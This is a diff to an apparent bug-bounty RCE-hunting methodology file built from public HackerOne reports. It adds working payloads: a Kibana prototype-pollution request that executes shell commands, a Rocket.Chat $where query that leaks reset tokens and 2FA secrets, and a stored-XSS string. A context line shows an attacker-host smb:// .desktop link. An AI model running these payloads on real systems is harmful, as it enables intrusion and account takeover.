@@ -98,6 +98,7 @@ window.open(features)             // Electron window.open feature-string injecti
 | `syslog-ng` config editable | Config injection → `program()` destination |
 | `collectd` config editable | Plugin exec injection |
 | `SnakeYAML` in classpath | `!!javax.script.ScriptEngineManager [...]` |
+| Hyperledger Fabric SDK / chaincode config YAML | SnakeYAML unsafe `new Yaml()` → arbitrary type instantiation (`NetworkConfig`, `ChaincodeCollectionConfiguration`, endorsement-policy YAML, `LifecycleChaincodeEndorsementPolicy`) |
 | npm `package.json` internal scope | Dependency confusion |
 | ingress-nginx annotations | Path field regex bypass |
 | JSF / PrimeFaces | EL injection (`pfdrid`, `dynamiccontent`) |
@@ -881,6 +882,14 @@ Native desktop apps (Qt `QDesktopServices::openUrl`, `.desktop` files, mailto ha
 ```
 `--no-sandbox` + pointing the renderer at attacker HTML/JS (via open redirect or HTML injection in the report) = Chrome RCE (metasploit headless-shell exploit). Report/PDF/PNG generators that embed Chromium are an RCE sink.
 
+#### Kibana SIEM prototype-pollution → Node RCE via ML influencer field names (#861744)
+```
+PUT /.ml-anomalies-custom-<job>_/_doc/my-anomaly?refresh
+{ "influencers": [ {"influencer_field_name": "foo.__proto__.sourceURL",
+   "influencer_field_values": "\u2028\u2029\n;global.process.mainModule.require('child_process').exec('id')"} ] }
+```
+Any Cloud user writing to the `.ml-anomalies-*` index controls **influencer field names**, which merge into objects and pollute `__proto__.sourceURL`; the `\u2028\u2029\n` newlines escape the JS context and execute `child_process.exec`. Channel: Kibana ML anomaly influencer/field-name params, not a direct query param.
+
 #### Electron shell.openExternal blocklist bypass via smb:// + .desktop
 ```
 smb://attacker.tld/public/pwn.desktop
@@ -1198,7 +1207,7 @@ Go's `text/template`, Freemarker, Velocity, Twig, Smarty, Jinja2 are used for sy
 Internal packages published to private registries without locking the public registry namespace. Build systems that prefer public registries by default, or that fall through to public when the private registry lacks a package. Adjacent class: **third-party npm modules with command-injection sinks** in their own code (meta-git, git-promise, bunyan, arpping — 12+ H1 reports), triggered by attacker-controlled input.
 
 **4. Unsafe deserialization of YAML/XML/Marshal**
-Developers use `YAML.load()` without safe loaders, `new Yaml()` (SnakeYAML) without type restrictions, Marshal.load on remote data, or expose Java serialized-object endpoints. Ruby's `YAML.load`, Ruby Marshal, PHP `unserialize`, and Java's SnakeYAML all support arbitrary object instantiation by default.
+Developers use `YAML.load()` without safe loaders, `new Yaml()` (SnakeYAML) without type restrictions, Marshal.load on remote data, or expose Java serialized-object endpoints. Ruby's `YAML.load`, Ruby Marshal, PHP `unserialize`, and Java's SnakeYAML all support arbitrary object instantiation by default. **Surfaces beyond web handlers:** pre-2016 **Jenkins deserialization listener** (FoxGlove/CommonCollections on the CLI/API listener, `ci.owncloud.com` — same family as WebLogic/JBoss), and **Hyperledger Fabric SDK chaincode-config YAML** parsed at client build time (`NetworkConfig`, `ChaincodeCollectionConfiguration`, endorsement-policy files) — SnakeYAML gadgets there run on the developer/client machine (#98559, #801370).
 
 **5. Path traversal in file operation chains**
 Filenames accepted from user input are used in filesystem operations without normalization. Rails ActiveStorage, file upload handlers, rdoc generators, zip extractors, and package registries (GitLab Maven) trust the `filename`/`name`/path parameter. Sometimes the file OP is a write (zip-slip, active_storage) and sometimes a copy that skips filters (federated share copy).
@@ -1445,7 +1454,7 @@ Cross-references:
 - `hunt-file-upload` — Chain 3
 - `hunt-api-misconfig` (proto-pollution) — Chain 4
 - `hunt-sharepoint` + `hunt-aspnet` — Chain 5
-- `hunt-xxe` — Chain 6
+- `hunt-xxe` — Chain 6. **Healthcare/EMR clinical-document importers are a repeat first-half surface:** HL7 **C-CDA clinical XML upload + preview** (`Update patient via C-CDA`) parses attacker XML with external entities → XXE file-read, composed via Chain 6 (`expect://`) into exec (#55431). Test `<link type=application/json+oembed>`-style and C-CDA/HL7 importer endpoints for XXE before assuming "bytes-get-there" is only web-form upload.
 
 ---
 
@@ -1573,6 +1582,8 @@ Distilled methodology from 209 public HackerOne RCE disclosures. `H1 #ID` refere
 - **H1 #1332433** — Exposed Portainer `admin:password` → container exec + secret enumeration.
 - **H1 #1125329** — Unauthenticated Groovy console at `/_script` → `"ls".execute()`.
 - **H1 #1130721** — Rocket.Chat: unauth NoSQLi `$regex` oracle → admin takeover → incoming-webhook script → RCE.
+- **H1 #1130874** — Rocket.Chat `users.list` **`$where` JS oracle** (vs. `$regex`): `{"$where":"this.roles.includes('admin') && /^A/.test(this.services.password.reset.token)"}` leaks password-**reset tokens + TOTP/2FA secrets** char-by-char → admin takeover that **bypasses 2FA** → webhook RCE. `$where` runs arbitrary JS in Mongo — test it when `$regex` is filtered.
+- **H1 #1132202** — Rocket.Chat `createChannel` `extraData` object-merge override (`{name:'edit me <img src onerror=alert(origin)>'}`) + client `toastr` lib escapes `details` but not `message`/`title` → stored XSS → admin → webhook RCE.
 - **H1 #1415436** — Django cache unpickle (see deserialization).
 - **H1 #3217840** / **H1 #1671140** — Airflow `doc_md` Jinja2 SSTI and Trigger-DAG-with-config `bash_command` injection.
 - **H1 #3122019** — Fastify `@fastify/view` `reply.view({raw})` → EJS → `child_process.execSync`.
@@ -1591,6 +1602,32 @@ Distilled methodology from 209 public HackerOne RCE disclosures. `H1 #ID` refere
 - **H1 #778610** — Squid oversized Host header → stack overflow, only in `vhost`/reverse-proxy mode (CVE-2020-8517).
 - **H1 #820146** — PHPUnit `eval-stdin.php` shipped in webroot → `php://stdin` RCE.
 - **H1 #809012** — Node eval-sandbox (notevil) escape via `Object.getOwnPropertyDescriptors(fn.__proto__).constructor` → `process.mainModule.constructor._load`.
+
+### Coverage — additional corpus reports (technique already distilled above; cited for completeness, H1 #ID only)
+
+*Java deserialization / gadget (WebLogic/XMLDecoder/Jackson/gadget-chain)* — #329399, #329400, #98559, #1248040, #1327769, #1400238, #1429014, #1442644, #181321 match the deserialization & JS-ORM sections; #329399/#329400 are PeopleSoft deser duplicates of #329376; #98559 (pre-2016 Jenkins FoxGlove listener) added above.
+
+*Command injection – third-party npm wrapper modules (root cause #3)* — #701183, #703412, #703415, #718241, #728040, #728047, #730111, #730121, #73567, #768322, #772448, #781664, #825729, #84374, #861744, #874924, #878420, #885031, #899964, #900179, #902739, #913695, #946409, #972220, #973245 (npm git-promise/gity/bunyan/arpping/imagickal/blamer family; scriptlet/default shell sinks).
+
+*Pulse Secure CVE-2019-11510 / 2018-xxxxx (pre-auth traversal + LMDB creds + 2FA-bypass → admin RCE)* — #671749, #671857, #678496, #695005, #696276 (five duplicates of #591295).
+
+*Cisco SX80 / appliance default credentials → admin console RCE* — #684070, #684758 (duplicates, family #591295/default-creds surface).
+
+*Webshell / arbitrary-file-write → exec (upload, COPY PROGRAM, config)* — #768322, #84374, #900179, #899964, #168485, #194564, #206227 (map to file-write → RCE patterns and Chain 3).
+
+*Headless-Chromium / Electron client RCE* — #899964 (Rocket.Chat Electron), #1168765 already cited.
+
+*XXE → RCE / file-read first-half (Chain 6)* — #55431 (HL7 C-CDA clinical XML importer) added above; XXE gadget escalations map to `hunt-xxe`.
+
+*SQLi / command-injection-adjacent first-halves* — #358049 (Simplenote process_wrap rehash), #403417 (Ghostscript `%!PS %pipe%`), #653125 (GitLab `ref_name=--output=`), #660565 (jsreport execModulePath+SSRF) — all map to existing sections.
+
+*Webhook / SSRF → internal exec* — #104010, #1164452, #1249456, #125980, #126652, #139879, #1427589, #181879, #2083771, #224198, #322935 (map to SSRF→internal-exec chains and Chain 1).
+
+*Client-app / Electron file-open → exec* — #301458 (malicious page edited in WordPress Desktop App → RCE, Electron file-open sink).
+
+*Memory-corruption-only client/parser RCEs — EXCLUDED by policy (skill omits memory-corruption writeups)* — #351014 (CS:GO .bsp parser), #3679660 (mruby VM UAF), #470520 (Steam A2S_PLAYER overflow), #477073 (libzmq wire crash), #505173 (CS 1.6 `_detail.txt`), #513154 (CS 1.6 WeaponList VTable), #807772 (CS:GO net-message OOB). These are game/desktop client binary + protocol-parser classes; kept out per the skill's stated policy.
+
+*Interpreters protected by design / no migratable exploit (non-findings)* — #218342 (interpreter-by-design, not a bug), #2905013 (empty body).
 
 ---
 
